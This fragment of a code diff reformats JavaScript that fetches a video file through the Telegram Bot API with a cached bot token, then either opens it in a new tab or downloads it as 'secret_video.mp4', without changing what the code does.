       .then(function(r) { return r.json(); })
       .then(function(res) {
-        if (!res || !res.ok || !res.result || !res.result.file_path) {
-          alert("Failed to fetch video from Telegram.");
-          return;
-        }
+        if (!res || !res.ok || !res.result || !res.result.file_path) { alert("Failed to fetch video from Telegram."); return; }
         var fileUrl = "https://api.telegram.org/file/bot" + encodeURIComponent(tgTokenCached) + "/" + res.result.file_path;
-        if (!forceDownload) {
-          window.open(fileUrl, "_blank");
-        } else {
-          fetch(fileUrl)
-            .then(function(resp) { return resp.blob(); })
-            .then(function(blob) {
-              var a = document.createElement("a");
-              a.href = URL.createObjectURL(blob);
-              a.download = fileName || "secret_video.mp4";
-              document.body.appendChild(a);
-              a.click();
-              document.body.removeChild(a);
-            })
-            .catch(function() {
-              window.open(fileUrl, "_blank");
-            });
+        if (!forceDownload) { window.open(fileUrl, "_blank"); }
+        else {
+          fetch(fileUrl).then(function(resp) { return resp.blob(); }).then(function(blob) {
+            var a = document.createElement("a");
+            a.href = URL.createObjectURL(blob); a.download = fileName || "secret_video.mp4";
+            document.body.appendChild(a); a.click(); document.body.removeChild(a);
+          }).catch(function() { window.open(fileUrl, "_blank"); });
         }
       });
   }
